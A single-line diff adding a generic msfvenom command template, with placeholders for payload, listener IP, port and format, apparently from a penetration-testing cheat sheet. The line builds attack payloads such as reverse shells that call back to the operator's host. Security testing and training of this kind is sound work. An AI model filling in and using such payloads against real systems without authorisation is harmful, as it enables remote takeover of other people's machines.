@@ -1,0 +1,1 @@
+msfvenom -p <payload> LHOST=<your_ip> LPORT=<port> -f <format>
